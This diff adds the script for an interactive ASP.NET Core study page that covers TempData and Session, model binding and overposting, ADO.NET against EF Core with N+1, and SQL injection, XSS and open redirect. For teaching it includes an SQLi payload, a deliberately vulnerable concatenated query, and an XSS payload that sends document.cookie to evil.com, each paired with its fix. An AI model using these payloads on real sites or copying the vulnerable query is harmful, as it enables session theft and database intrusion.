+        srvH: '<div class="tmini">TempData["msg"] → "Order saved"<small>read succeeds</small></div><div class="tmini">ViewData["Title"] = "Orders";</div><div class="tmini">return View();  // reads session too</div>' +
+          '<div class="ck">Session store · abc123 → user=ram</div>',
+        resH: '<div class="tmini"><b>200 OK</b></div>' +
+          '<div class="ck del">Set-Cookie: TempData=; expires=Thu, 01 Jan 1970<small>deleted — the value was read</small></div>' +
+          '<div class="tmini dim">HTML: "Order saved" + "Hi ram" — the message is shown exactly once.</div>',
+        tracks: [
+          ["set", "set + rendered here", "ViewData (one request)", "Index's own ViewData[\"Title\"] is written into this response's HTML — and dies with it."],
+          ["live", "read → deleted", "TempData (one redirect)", "The message was displayed once; the server deletes the cookie in this very response."],
+          ["live", "live", "Session (whole session)", "Session id abc123 still maps to user=ram on the server."]
+        ]
+      },
+      {
+        title: "Refresh (F5) → GET /Orders/Index again",
+        reqH: '<div class="tmini"><b>GET</b> /Orders/Index</div>' +
+          '<div class="ck">Cookie: .AspNetCore.Session=abc123</div>' +
+          '<div class="ck gone">Cookie: TempData<small>was deleted in the previous response</small></div>',
+        srvH: '<div class="tmini">TempData["msg"] → null</div><div class="tmini">ViewData["Title"] = "Orders";<small>fresh for this request</small></div><div class="tmini">return View();</div>' +
+          '<div class="ck">Session store · abc123 → user=ram</div>',
+        resH: '<div class="tmini"><b>200 OK</b></div><div class="tmini dim">HTML: "Hi ram" only — no "Order saved" banner. No TempData cookie is sent.</div>',
+        tracks: [
+          ["set", "fresh for this request", "ViewData (one request)", "Each request sets its own ViewData — it never crosses requests."],
+          ["dead", "gone", "TempData (one redirect)", "Read once = gone. That is exactly why it fits the Post-Redirect-Get message pattern."],
+          ["live", "live", "Session (whole session)", "Still logged in — until the idle timeout (default 20 min) or Abandon()."]
+        ]
+      }
+    ];
+    var i = 0;
+    body.innerHTML =
+      '<div class="vcard">' +
+        '<div class="vctl" id="stctl"></div>' +
+        '<p class="vnote" id="stitle" style="margin:0 0 10px;color:var(--txt);font-weight:600"></p>' +
+        '<div class="tracegrid" id="strace"></div>' +
+        '<div class="tracks" id="stracks"></div>' +
+      '</div>' +
+      '<div class="vcard"><h3 class="vh3">The code behind the trace</h3>' +
+        '<pre class="code">' + esc([
+          "// POST action — save, set a one-shot message, redirect (Post-Redirect-Get)",
+          "TempData[\"msg\"] = \"Order saved\";",
+          "return RedirectToAction(\"Index\");",
+          "",
+          "// GET action / Index.cshtml — the message is read once and the cookie is deleted",
+          "@if (TempData[\"msg\"] is string m) { <div class=\"ok\">@m</div> }",
+          "",
+          "// Session: registration in Program.cs",
+          "builder.Services.AddDistributedMemoryCache();  // store (Redis/SQL in a farm)",
+          "builder.Services.AddSession();",
+          "app.UseSession();",
+          "",
+          "// set / read — the data stays on the server, the cookie holds only the id",
+          "HttpContext.Session.SetString(\"user\", \"ram\");",
+          "var user = HttpContext.Session.GetString(\"user\");"
+        ].join("\n")) + '</pre>' +
+        '<p class="vnote"><b>Peek vs read:</b> <code>TempData[\"msg\"]</code> reads and deletes; <code>TempData.Peek(\"msg\")</code> reads and keeps it for one more request. <code>TempData.Keep(\"msg\")</code> keeps a key you already read.</p>' +
+      '</div>';
+
+    var traceEl = body.querySelector("#strace"), tracksEl = body.querySelector("#stracks"), titleEl = body.querySelector("#stitle");
+    function draw() {
+      var s = STEPS[i];
+      titleEl.textContent = s.title;
+      traceEl.innerHTML =
+        '<div class="tcard"><h4>Request · browser → server</h4>' + s.reqH + '</div>' +
+        '<div class="tcard"><h4>Server · action + memory</h4>' + s.srvH + '</div>' +
+        '<div class="tcard"><h4>Response · server → browser</h4>' + s.resH + '</div>';
+      tracksEl.innerHTML = s.tracks.map(function (t) {
+        return '<div class="track"><span class="st ' + t[0] + '">' + esc(t[1]) + '</span><b>' + esc(t[2]) + '</b>' + esc(t[3]) + '</div>';
+      }).join("");
+      if (st) st.refresh();
+    }
+    var st = stepper(body.querySelector("#stctl"), {
+      getCount: function () { return STEPS.length; },
+      getIndex: function () { return i; },
+      setIndex: function (n) { i = n; },
+      draw: draw,
+      label: function (n) { return "Step " + (n + 1) + " of " + STEPS.length; },
+      autoMs: 2400
+    });
+    draw();
+  }
+},
+
+/* ---------------- 6 · model binding ---------------- */
+{
+  id: "binding", nav: "Model binding", u: "U4",
+  tag: "U4 · ncc-19 / ncc-76", title: "Model binding: names, not shapes — and the admin field that wasn't on the form",
+  hook: "The binder never looks at your HTML. It collects every key in the request and matches it to a property with the same name. If the action takes the database entity, DevTools can add fields the page never showed — that's <b>overposting</b>.",
+  logic:
+    "<p><b>Model binding turns the request into action parameters.</b> Value providers feed it: route values (<code>/Products/Edit/5</code> → <code>id = 5</code>), query string (<code>?page=2</code>), form fields (the POST body), the JSON body with <code>[FromBody]</code>, headers and files — plus services via <code>[FromServices]</code>. Missing or unconvertible values become entries in <code>ModelState</code>.</p>" +
+    "<p><b>Validation runs in the same pass.</b> Data annotations on the model — <code>[Required]</code>, <code>[StringLength(50)]</code>, <code>[Range(1, 100000)]</code>, <code>[EmailAddress]</code>, <code>[RegularExpression]</code>, <code>[Compare]</code> — are checked after binding and their failures join <code>ModelState</code>. The action must gate on <code>if (!ModelState.IsValid) return View(model);</code> — the browser's client-side validation is a convenience, not security. With <code>[ApiController]</code>, an invalid <code>ModelState</code> automatically returns <b>400 ProblemDetails</b>.</p>" +
+    "<p><b>Overposting (mass assignment):</b> the binder binds <i>any</i> request key that matches a property of the bound type — not only the inputs that were on the original form. Binding an entity directly lets a crafted POST set fields such as <code>IsAdmin</code>. <b>Fix:</b> bind a DTO / ViewModel containing only the editable fields, then copy them to the entity. <code>[BindNever]</code> on sensitive properties or <code>[Bind(Include = …)]</code> if you cannot use a DTO.</p>",
+  myth: { m: "The model binder only fills the fields that were on the form.", t: "It matches request keys to model property names. Any extra key with a matching name (like IsAdmin=true) is bound too — unless the action takes a DTO without that property." },
+  marks: [
+    ["Definition + sources · 1.5", "The binder fills action parameters from route, query, form, body and headers (and DI); failures go to <code>ModelState</code>."],
+    ["Model + annotations · 1", "Class with <code>[Required]</code>, <code>[StringLength(50)]</code>, <code>[Range(1, 100000)]</code>, <code>[EmailAddress]</code> and error messages."],
+    ["ModelState guard · 1", "<code>if (!ModelState.IsValid) return View(model);</code> — the server re-checks before any save."],
+    ["DTO / overposting · 1.5", "Bind a ViewModel with only editable fields; entity binding lets extra keys set <code>IsAdmin</code>."]
+  ],
+  refs: ["ncc-19", "ncc-76"],
+  build: function (body) {
+    var target = "entity";
+    body.innerHTML =
+      '<div class="vcard">' +
+        '<h3 class="vh3">Send a form — and the hidden keys DevTools can add</h3>' +
+        '<div class="bindgrid">' +
+          '<div>' +
+            '<div class="field"><label>Name (on the form)</label><input id="bname" type="text" spellcheck="false" value="Laptop" /></div>' +
+            '<div class="field"><label>Price (on the form)</label><input id="bprice" type="text" spellcheck="false" value="900" /></div>' +
+            '<label class="chk"><input type="checkbox" id="badmin" /> Attacker adds <code>IsAdmin=true</code> in DevTools</label>' +
+            '<label class="chk"><input type="checkbox" id="bstock" /> Attacker adds <code>Stock=9999</code> in DevTools</label>' +
+            '<p class="vnote" style="margin-top:10px">Try: clear <b>Name</b> or type <code>abc</code> for <b>Price</b> to see <code>ModelState</code> fail before anything is saved.</p>' +
+          '</div>' +
+          '<div>' +
+            '<div class="seg" id="btarget" style="margin-bottom:9px">' +
+              '<button data-bt="entity" aria-pressed="true">Action takes Product (entity)</button>' +
+              '<button data-bt="dto" aria-pressed="false">Action takes ProductFormDto</button>' +
+            '</div>' +
+            '<div class="field"><label>Raw request body the network carries</label><pre class="code" id="braw" style="margin:0"></pre></div>' +
+            '<p class="vnote" style="margin-top:8px"><b>Sources the binder reads:</b> route <code>/Products/Edit/5</code> · query <code>?page=2</code> · form body (above) · JSON body <code>[FromBody]</code> · header <code>[FromHeader]</code> · DI <code>[FromServices]</code>.</p>' +
+          '</div>' +
+        '</div>' +
+      '</div>' +
+      '<div class="vcard">' +
+        '<h3 class="vh3">How the binder matches request keys to the model</h3>' +
+        '<div id="brows"></div>' +
+        '<div id="bmsg"></div>' +
+      '</div>' +
+      '<div class="vcard"><h3 class="vh3">The two models — and the safe controller</h3>' +
+        '<pre class="code">' + esc([
+          "public class Product                              // entity — bound directly = risky",
+          "{",
+          "    public int Id { get; set; }",
+          "    [Required] public string? Name { get; set; }",
+          "    [Range(1, 100000)] public decimal Price { get; set; }",
+          "    public bool IsAdmin { get; set; }             // ← attacker sets this",
+          "    public int Stock { get; set; }",
+          "}",
+          "",
+          "public class ProductFormDto                       // what the form is allowed to set",
+          "{",
+          "    [Required] public string? Name { get; set; }",
+          "    [Range(1, 100000)] public decimal Price { get; set; }",
+          "}",
+          "",
+          "[HttpPost]",
+          "public IActionResult Create(ProductFormDto f)",
+          "{",
+          "    if (!ModelState.IsValid) return View(f);      // server-side guard",
+          "    _db.Products.Add(new Product { Name = f.Name, Price = f.Price });",
+          "    _db.SaveChanges();",
+          "    return RedirectToAction(\"Index\");",
+          "}"
+        ].join("\n")) + '</pre>' +
+        '<p class="vnote"><b>Don\'t confuse the two halves:</b> binding fills the object; validation decides whether to trust it. A binding error (e.g. <code>abc</code> for a decimal) and a validation error (e.g. empty <code>[Required]</code> field) both land in <code>ModelState</code>. <code>[ApiController]</code> turns an invalid <code>ModelState</code> into an automatic 400.</p>' +
+      '</div>';
+
+    var nameEl = body.querySelector("#bname"), priceEl = body.querySelector("#bprice"), adminEl = body.querySelector("#badmin"), stockEl = body.querySelector("#bstock");
+    var rawEl = body.querySelector("#braw"), rowsEl = body.querySelector("#brows"), msgEl = body.querySelector("#bmsg"), targetEl = body.querySelector("#btarget");
+
+    function draw() {
+      var name = nameEl.value, price = priceEl.value, admin = adminEl.checked, stock = stockEl.checked;
+      var isDto = target === "dto";
+      var parts = ["Name=" + enc(name), "Price=" + enc(price)];
+      if (admin) parts.push("IsAdmin=true");
+      if (stock) parts.push("Stock=9999");
+      rawEl.textContent = parts.join("&");
+      press(targetEl, "data-bt", target);
+
+      var errors = [];
+      if (name.trim() === "") errors.push("The Name field is required.");
+      var num = Number(price);
+      if (price.trim() === "") errors.push("The Price field is required.");
+      else if (!/^-?\d+(\.\d+)?$/.test(price.trim())) errors.push("The value '" + price + "' is not valid for Price.");
+      else if (num < 1 || num > 100000) errors.push("The field Price must be between 1 and 100000.");
+
+      var rows = [];
+      rows.push({
+        key: "Name", val: name === "" ? "(empty)" : '"' + name + '"', prop: "Name · string",
+        why: "matching property → bound" + (name.trim() === "" ? ", then [Required] fails" : ""),
+        st: name.trim() === "" ? ["bad", "bound → [Required] ✖"] : ["ok", "bound → Name ✓"]
+      });
+      if (price.trim() === "") rows.push({ key: "Price", val: "(empty)", prop: "Price · decimal", why: "missing → [Required] fails", st: ["bad", "no value → [Required] ✖"] });
+      else if (!/^-?\d+(\.\d+)?$/.test(price.trim())) rows.push({ key: "Price", val: '"' + price + '"', prop: "Price · decimal", why: "cannot convert to decimal → binding error added to ModelState", st: ["bad", "binding error ✖"] });
+      else if (num < 1 || num > 100000) rows.push({ key: "Price", val: price, prop: "Price · decimal", why: "bound as decimal, then [Range(1,100000)] fails", st: ["bad", "bound → [Range] ✖"] });
+      else rows.push({ key: "Price", val: price, prop: "Price · decimal", why: "matching property → bound", st: ["ok", "bound → Price ✓"] });
+      if (admin) {
+        if (isDto) rows.push({ key: "IsAdmin", val: "true", prop: "— no such property", why: "ProductFormDto has no IsAdmin — the binder has nowhere to put it", st: ["ign", "ignored ✓"] });
+        else rows.push({ key: "IsAdmin", val: "true", prop: "IsAdmin · bool", why: "a matching bool property exists on Product → the binder sets it", st: ["over", "bound → IsAdmin ⚠ overposted"] });
+      }
+      if (stock) {
+        if (isDto) rows.push({ key: "Stock", val: "9999", prop: "— no such property", why: "no Stock property on the DTO", st: ["ign", "ignored ✓"] });
+        else rows.push({ key: "Stock", val: "9999", prop: "Stock · int", why: "matching int property exists on Product → bound", st: ["over", "bound → Stock ⚠ overposted"] });
+      }
+      rowsEl.innerHTML = rows.map(function (r) {
+        return '<div class="brow ' + r.st[0] + '"><span class="bkey">' + esc(r.key) + '</span><span class="bval">' + esc(r.val) + ' → <b>' + esc(r.prop) + '</b> · ' + esc(r.why) + '</span><span class="bst">' + esc(r.st[1]) + '</span></div>';
+      }).join("");
+
+      if (errors.length) {
+        msgEl.className = "vmsg bad";
+        msgEl.innerHTML = "<b>ModelState.IsValid = false.</b> The action returns <code>View(form)</code> with these errors — nothing is saved. (With <code>[ApiController]</code> the same failure becomes an automatic <b>400 ProblemDetails</b>.)<ul class=\"ulist\"><li>" + errors.map(esc).join("</li><li>") + "</li></ul>";
+      } else if (isDto) {
+        msgEl.className = "vmsg ok";
+        msgEl.innerHTML = "<b>Saved — safely.</b> ModelState.IsValid = true → the action copies only <code>Name</code> and <code>Price</code> into a new <code>Product</code>. Even when the attacker adds <code>IsAdmin=true</code>, the DTO has no such property, so the binder ignores it. <b>New product saved with IsAdmin = false.</b>" + (admin ? " Tick <b>Product (entity)</b> above to see what would have happened without the DTO." : "");
+      } else if (admin || stock) {
+        msgEl.className = "vmsg bad";
+        msgEl.innerHTML = "<b>Saved — and overposted!</b> ModelState.IsValid = true → the action saves the bound entity directly. " + (admin ? "<code>IsAdmin=true</code> was bound and saved → the attacker just gave themselves admin. " : "") + (stock ? "<code>Stock=9999</code> was bound and saved. " : "") + "The form never showed those fields; the request body did. <b>Fix:</b> bind a DTO / ViewModel with only the allowed fields (or <code>[BindNever]</code>).";
+      } else {
+        msgEl.className = "vmsg warn";
+        msgEl.innerHTML = "<b>Saved — but the entity is bound to whatever names the client sends.</b> Nothing bad happened yet. Tick <i>IsAdmin=true</i> and submit again: the binder matches it to <code>Product.IsAdmin</code> even though no such field exists on the page.";
+      }
+    }
+    targetEl.addEventListener("click", function (e) {
+      var b = e.target.closest("[data-bt]"); if (!b) return;
+      target = b.dataset.bt; draw();
+    });
+    [nameEl, priceEl].forEach(function (el) { el.addEventListener("input", draw); });
+    [adminEl, stockEl].forEach(function (el) { el.addEventListener("change", draw); });
+    draw();
+  }
+},
+
+/* ---------------- 7 · ADO.NET / EF + N+1 ---------------- */
+{
+  id: "ado", nav: "ADO vs EF + N+1", u: "U5",
+  tag: "U5 · ncc-3 / ncc-20 / ncc-29", title: "ADO.NET & EF: two roads to the same database (+ the N+1 surprise)",
+  hook: "EF Core writes the same ADO.NET commands you would write by hand. The catch: <code>IQueryable</code> does nothing until you enumerate it, and one innocent <code>foreach</code> over navigation properties can fire <b>1 + N queries</b>.",
+  logic:
+    "<p><b>ADO.NET has two modes around the same objects.</b> <i>Connected:</i> the <code>Connection</code> stays open while a <code>Command</code> runs and a <code>DataReader</code> streams rows one at a time — fast, forward-only, least memory. <i>Disconnected:</i> a <code>DataAdapter</code> fills a <code>DataSet</code>/<code>DataTable</code> copy and closes the connection; you work offline, then <code>Update</code> sends the changes back. The five pieces: Connection, Command, DataReader, DataAdapter, DataSet.</p>" +
+    "<p><b>EF Core is an ORM on top:</b> a class maps to a table, a <code>DbContext</code> is the session with the database (change tracker + <code>DbSet&lt;T&gt;</code> properties). LINQ builds an expression tree — nothing is sent until <code>ToList()</code>, <code>FirstOrDefaultAsync()</code>, <code>Count()</code> etc. Then EF translates it to parameterised SQL, materialises rows as tracked entities, and <code>SaveChangesAsync()</code> writes every edit in one transaction.</p>" +
+    "<p><b>The N+1 trap:</b> bring navigation data with <code>Include(p =&gt; p.Author)</code> — one JOIN, one round trip. With lazy loading, touching <code>p.Author</code> inside a loop over N posts sends one query per post: N+1. For read-only screens add <code>AsNoTracking()</code> so EF skips change tracking.</p>",
+  myth: { m: "EF queries run when you write the LINQ line, and navigation properties are free.", t: "IQueryable is deferred — SQL runs on enumeration. Each lazy-loaded navigation inside a loop is another round trip (1 + N)." },
+  marks: [
+    ["Connection + Command · 2", "Connection opens the session; Command carries the SQL text and parameters and runs it via <code>ExecuteReader</code> / <code>ExecuteScalar</code> / <code>ExecuteNonQuery</code>."],
+    ["Reader vs Adapter · 2", "DataReader = connected, forward-only, read-only stream of rows. DataAdapter = fills a DataSet and reconciles changes back (disconnected)."],
+    ["EF flow · 2", "Model + DbContext / DbSet&lt;T&gt; → LINQ (<code>IQueryable</code>) → SQL executed on enumeration → change tracker → <code>SaveChangesAsync()</code>."],
+    ["N+1 fix · 1", "<code>Include(p =&gt; p.Author)</code> → one JOIN query instead of 1 + N round trips."]
+  ],
+  refs: ["ncc-3", "ncc-20", "ncc-29", "ncc-44", "ncc-71"],
+  build: function (body) {
+    var MODES = {
+      con: { label: "ADO.NET · connected (DataReader)", steps: [
+        { t: "Open the connection", d: "Create SqlConnection with the connection string and open it — or take one from the connection pool.", code: 'using var con = new SqlConnection(cs);\ncon.Open();' },
+        { t: "Create the command + parameters", d: "The SQL text and the value travel separately; the parameter is added to the command, never concatenated into the SQL.", code: 'var cmd = new SqlCommand("SELECT ID, Name, Price FROM BOOK WHERE Price > @p", con);\ncmd.Parameters.AddWithValue("@p", 1000);' },
+        { t: "ExecuteReader()", d: "Runs the query and returns a forward-only, read-only stream of rows; the connection stays open while you read.", code: 'using var r = cmd.ExecuteReader();' },
+        { t: "Loop the rows", d: "Read() moves to the next row — only the current row is in memory. Map each column into a C# object.", code: 'var list = new List<Book>();\nwhile (r.Read())\n{\n    list.Add(new Book {\n        ID = (int)r["ID"],\n        Name = r["Name"].ToString(),\n        Price = (decimal)r["Price"]\n    });\n}' },
+        { t: "Dispose / close", d: "The using blocks close the reader and the connection; the connection goes back to the pool (the socket is reused, not torn down).", code: '// end of using scope → Dispose() on reader and connection' }
+      ]},
+      disc: { label: "ADO.NET · disconnected (DataAdapter + DataSet)", steps: [
+        { t: "Connection + DataAdapter", d: "The DataAdapter is the bridge between the database and an in-memory DataSet; it can open and close the connection itself.", code: 'using var con = new SqlConnection(cs);\nvar da = new SqlDataAdapter("SELECT ID, Name, Price FROM BOOK", con);' },
+        { t: "Fill the DataSet", d: "Fill opens the connection, reads the rows into an in-memory copy, and closes it automatically.", code: 'var ds = new DataSet();\nda.Fill(ds, "BOOK");' },
+        { t: "Work offline", d: "The DataSet holds tables, rows, constraints and relations — no live database needed. Edit as a local copy.", code: 'var t = ds.Tables["BOOK"];\nt.Rows[0]["Price"] = 1200m;' },
+        { t: "Track the changes", d: "Each row has a RowState (Added / Modified / Deleted / Unchanged); BeginEdit / EndEdit manage an edit.", code: 't.Rows[0].BeginEdit();\nt.Rows[0]["Price"] = 1200m;\nt.Rows[0].EndEdit();' },
+        { t: "Update back to the DB", d: "The adapter reconciles changes; SqlCommandBuilder generates the INSERT / UPDATE / DELETE commands (table needs a primary key).", code: 'var cb = new SqlCommandBuilder(da);\nda.Update(ds, "BOOK");' }
+      ]},
+      ef: { label: "EF Core · ORM (LINQ)", steps: [
+        { t: "Model + DbContext", d: "A plain class maps to a table; the DbContext is the session with the database and holds a DbSet<T> per entity.", code: 'public class Book { public int ID { get; set; } public string Name { get; set; } public decimal Price { get; set; } }\n\npublic class AppDbContext : DbContext\n{\n    public DbSet<Book> Books => Set<Book>();\n}' },
+        { t: "Build an IQueryable", d: "This line builds an expression tree only — no SQL is sent yet. That is deferred execution.", code: 'var q = db.Books.Where(b => b.Price > 1000);\n// SQL sent so far: 0' },
+        { t: "Enumerate → SQL runs", d: "ToList / foreach / FirstOrDefaultAsync triggers translation to parameterised SQL — this is the first round trip.", code: 'var list = await q.ToListAsync();\n// SQL: SELECT [b].[ID], [b].[Name], [b].[Price] FROM [BOOK] AS [b] WHERE [b].[Price] > @__p_0' },
+        { t: "Track the entities", d: "Rows become tracked entities: EF snapshots their values so it can detect edits later.", code: 'list[0].Price = 1200m;\n// change tracker marks this entity Modified' },
+        { t: "SaveChangesAsync()", d: "Every tracked change is written together in one transaction (INSERT / UPDATE / DELETE).", code: 'db.Books.Add(new Book { Name = "C#", Price = 900 });\nawait db.SaveChangesAsync();' }
+      ]}
+    };
+    var cur = "con", i = 0;
+    body.innerHTML =
+      '<div class="vcard">' +
+        '<div class="vctl seg" id="dmode">' + Object.keys(MODES).map(function (k) { return '<button data-dm="' + k + '" aria-pressed="false">' + esc(MODES[k].label) + '</button>'; }).join("") + '</div>' +
+        '<div class="vctl"><span class="vstep" id="dstep" style="margin-left:0"></span></div>' +
+        '<div class="pipe" id="dpipe"></div>' +
+        '<div class="vkey" id="dkey"></div>' +
+        '<pre class="code" id="dcode"></pre>' +
+      '</div>' +
+      '<div class="vcard">' +
+        '<div class="vctl"><h3 class="vh3" style="margin:0">Surprise: one innocent loop can run 1 + N queries</h3><span class="ncount"><span id="ncnt">0</span><small>SQL round trips</small></span></div>' +
+        '<div class="vctl"><button class="ghost" id="nbad">Run: naive loop (lazy loading)</button><button class="go" id="ngood">Run: Include(p =&gt; p.Author)</button></div>' +
+        '<pre class="code" id="ncode"></pre>' +
+        '<div class="qchips" id="nchips"></div>' +
+        '<p class="vnote" id="nnote">Press a button: 6 posts, each with an Author. Watch the round trips.</p>' +
+      '</div>';
+
+    var modeEl = body.querySelector("#dmode"), pipeEl = body.querySelector("#dpipe"), keyEl = body.querySelector("#dkey"), codeEl = body.querySelector("#dcode"), stepEl = body.querySelector("#dstep");
+    function draw() {
+      press(modeEl, "data-dm", cur);
+      var m = MODES[cur];
+      pipeEl.innerHTML = m.steps.map(function (s, k) {
+        var cl = k < i ? "pass" : k === i ? "now" : "";
+        return '<div class="stage ' + cl + '"><span class="no">' + (k + 1) + '</span><span class="name">' + esc(s.t) + '</span><span class="desc">' + esc(s.d) + '</span></div>';
+      }).join("");
+      keyEl.innerHTML = '<b>' + esc(m.steps[i].t) + '</b><span>' + esc(m.steps[i].d) + '</span>';
+      codeEl.textContent = m.steps[i].code;
+      stepEl.textContent = "Step " + (i + 1) + " of " + m.steps.length + " · " + (cur === "ef" ? "EF Core" : cur === "disc" ? "ADO.NET disconnected" : "ADO.NET connected");
+      body.querySelector("#dprev").textContent = "← Prev";
+      body.querySelector("#dnext").textContent = "Next →";
+    }
+    // prev / next controls
+    var ctl = document.createElement("div");
+    ctl.className = "vctl";
+    ctl.innerHTML = '<button class="ghost" id="dprev">← Prev</button><button class="ghost" id="dnext">Next →</button>';
+    body.querySelector("#dstep").parentNode.appendChild(ctl);
+    body.querySelector("#dprev").addEventListener("click", function () { i = Math.max(0, i - 1); draw(); });
+    body.querySelector("#dnext").addEventListener("click", function () { i = Math.min(MODES[cur].steps.length - 1, i + 1); draw(); });
+    modeEl.addEventListener("click", function (e) {
+      var b = e.target.closest("[data-dm]"); if (!b) return;
+      cur = b.dataset.dm; i = 0; draw();
+    });
+    draw();
+
+    // N+1
+    var ncnt = body.querySelector("#ncnt"), nchips = body.querySelector("#nchips"), nnote = body.querySelector("#nnote"), ncode = body.querySelector("#ncode");
+    var nTimer = null;
+    var CODE_BAD = [
+      "// Lazy loading ON (proxies): touching a navigation property fires a query",
+      "var posts = await db.Posts.ToListAsync();                 // 1 query",
+      "foreach (var p in posts)",
+      "    Console.WriteLine(p.Title + \" — \" + p.Author.Name);   // +1 query EACH"
+    ].join("\n");
+    var CODE_GOOD = [
+      "// Eager loading: one JOIN returns posts and authors together",
+      "var posts = await db.Posts.Include(p => p.Author).ToListAsync();   // 1 query",
+      "foreach (var p in posts)",
+      "    Console.WriteLine(p.Title + \" — \" + p.Author.Name);            // no extra query"
+    ].join("\n");
+    function runN(kind) {
+      clearT();
+      ncode.textContent = kind === "bad" ? CODE_BAD : CODE_GOOD;
+      var chips = kind === "bad"
+        ? ["1 · SELECT posts", "2 · Author of post 1", "3 · Author of post 2", "4 · Author of post 3", "5 · Author of post 4", "6 · Author of post 5", "7 · Author of post 6"]
+        : ["1 · SELECT posts JOIN authors"];
+      nchips.innerHTML = chips.map(function (c) { return '<span class="qchip' + (kind === "bad" ? " bad" : " good") + '">' + esc(c) + '</span>'; }).join("");
+      ncnt.textContent = "0";
+      var els = nchips.querySelectorAll(".qchip"), n = 0;
+      nnote.textContent = kind === "bad" ? "Counting round trips…" : "Counting round trips…";
+      nTimer = every(function () {
+        if (n >= els.length) {
+          clearInterval(nTimer);
+          if (kind === "bad") {
+            nnote.innerHTML = "<b>7 round trips</b> for 6 posts: 1 for the list + 1 per post. Each trip pays network latency — 50 posts on a page becomes <b>51 queries</b>. Fix: <code>Include(p =&gt; p.Author)</code> (one JOIN) or project with <code>Select(p =&gt; new { p.Title, Author = p.Author.Name })</code>. Read-only screens: <code>AsNoTracking()</code>.";
+          } else {
+            nnote.innerHTML = "<b>1 round trip.</b> <code>Include</code> tells EF to fetch the navigation in the same SQL via a JOIN; the change tracker does not need to come back for more. This is eager loading — the alternative to lazy loading (N+1) when you know you need the related rows.";
+          }
+          return;
+        }
+        els[n].classList.add("on");
+        n++;
+        ncnt.textContent = String(n);
+      }, kind === "bad" ? 300 : 450);
+    }
+    body.querySelector("#nbad").addEventListener("click", function () { runN("bad"); });
+    body.querySelector("#ngood").addEventListener("click", function () { runN("good"); });
+  }
+},
+
+/* ---------------- 8 · one bug, three doors ---------------- */
+{
+  id: "web", nav: "One bug, 3 doors", u: "U8",
+  tag: "U8 · ncc-9 / ncc-37 / ncc-58 / ncc-72", title: "One bug, three doors: SQLi, XSS and open redirect",
+  hook: "SQL injection, cross-site scripting and open redirect are not three unrelated topics. Each is the same mistake — a value from the user gets promoted to something the system treats as <b>instructions</b>: SQL syntax, HTML/JavaScript, or a destination URL.",
+  logic:
+    "<p><b>SQL injection</b> — input crosses into SQL syntax. The database parses the user's characters as part of the query. Stop it by <b>parameterising</b>: the value stays on the data channel.</p>" +
+    "<p><b>Cross-site scripting (XSS)</b> — input crosses into HTML/JavaScript markup. The browser cannot tell the attacker's <code>&lt;script&gt;</code> from the site's own. <b>Stored XSS</b> saves the payload in the database (comment box, profile) and runs it for every visitor; <b>reflected XSS</b> bounces it back from the URL; <b>DOM XSS</b> is client-side JS writing user input into <code>innerHTML</code>. Stop it by <b>output-encoding at render time</b> — Razor's <code>@</code> HTML-encodes automatically, and you must never <code>Html.Raw</code> user data — plus input validation, a Content-Security-Policy, and <code>HttpOnly</code> cookies to limit what a script can steal.</p>" +
+    "<p><b>Open redirect</b> — input crosses into the browser's <i>destination</i>. After login, apps redirect to a <code>returnUrl</code> parameter; the victim trusts the link because it starts on the real site, and the attacker points it at a look-alike. Stop it by checking <code>Url.IsLocalUrl(returnUrl)</code> (or <code>LocalRedirect()</code>, or an allowlist); never pass raw input to <code>Redirect()</code>.</p>" +
+    "<p><b>The one-liner for the exam:</b> never let input become code — encode on output, parameterise queries, and validate every redirect target.</p>",
+  myth: { m: "XSS is stopped by validating the input form, and open redirect is harmless because the first site is genuine.", t: "Validation helps, but encoding on output is the defence (context matters). And an open redirect on a real domain is exactly what makes phishing convincing." },
+  marks: [
+    ["SQLi · 1.5", "Data becomes SQL syntax → parameterise the query."],
+    ["XSS · 2", "Data becomes HTML/JS: a stored <code>&lt;script&gt;</code> runs in every viewer's browser; encode output, never <code>Html.Raw</code>, add CSP and HttpOnly."],
+    ["Open redirect · 1", "An unvalidated <code>returnUrl</code> sends the user to evil.com; check <code>Url.IsLocalUrl</code> or use an allowlist."],
+    ["One principle · 0.5", "Keep data out of the code channel; encode at the boundary where it lands."]
+  ],
+  refs: ["ncc-9", "ncc-58", "ncc-37", "ncc-72"],
+  build: function (body) {
+    var door = "sql";
+
+    var SQL_HTML =
+      '<dl class="kv">' +
+        '<dt>Boundary</dt><dd>User text → <b>SQL syntax</b> (the database parser)</dd>' +
+        '<dt>Payload</dt><dd><code>\' OR \'1\'=\'1\' --</code></dd>' +
+        '<dt>What it becomes</dt><dd><code>WHERE Name=\'\' OR 1=1 --\' AND Password=\'…\'</code> → the WHERE is always true and the password check is commented out</dd>' +
+        '<dt>The fix</dt><dd>Parameters: <code>@name</code> + <code>Parameters.AddWithValue</code> (or EF LINQ / <code>FromSqlInterpolated</code>). The value is bound as data after parsing.</dd>' +
+      '</dl>' +
+      '<div class="vctl" style="margin-top:12px"><button class="ghost" data-goto="sqli">Open the full SQLi walkthrough →</button></div>' +
+      '<pre class="code">' + esc([
+        "// vulnerable",
+        "var cmd = new SqlCommand(\"SELECT * FROM Users WHERE Name='\" + name + \"' AND Password='\" + pw + \"'\", con);",
+        "",
+        "// fixed — the parser never sees the value",
+        "var cmd = new SqlCommand(\"SELECT * FROM Users WHERE Name=@n AND Password=@p\", con);",
+        "cmd.Parameters.AddWithValue(\"@n\", name);",
+        "cmd.Parameters.AddWithValue(\"@p\", pw);"
+      ].join("\n")) + '</pre>';
+
+    var HTML_HTML =
+      '<dl class="kv">' +
+        '<dt>Boundary</dt><dd>User text → <b>HTML / JavaScript markup</b> (the browser parser)</dd>' +
+        '<dt>Payload</dt><dd><code>&lt;script&gt;fetch(\'https://evil.com?c=\'+document.cookie)&lt;/script&gt;</code></dd>' +
+        '<dt>What it becomes</dt><dd>A real <code>&lt;script&gt;</code> tag running with the site\'s origin — it can read the page and, if the cookie isn\'t <code>HttpOnly</code>, the session cookie.</dd>' +
+        '<dt>The fix</dt><dd>Razor encodes <code>@comment</code> by default (<code>&lt;script&gt;</code> shows as text). Never <code>@Html.Raw(userInput)</code>. Add CSP and <code>HttpOnly</code> cookies; validate input on the way in.</dd>' +
+      '</dl>' +
+      '<div class="scrollx"><table class="vtbl" style="margin-top:12px"><tr><th>Kind</th><th>Where the payload sits</th><th>Who runs it</th><th>Where to fix</th></tr>' +
+        '<tr><td>Stored</td><td>Saved in the DB — comment, profile, order note</td><td>Every visitor who views the page</td><td>Encode on output; validate input</td></tr>' +
+        '<tr><td>Reflected</td><td>In the URL, echoed back by the page</td><td>The victim who opens the crafted link</td><td>Encode on output</td></tr>' +
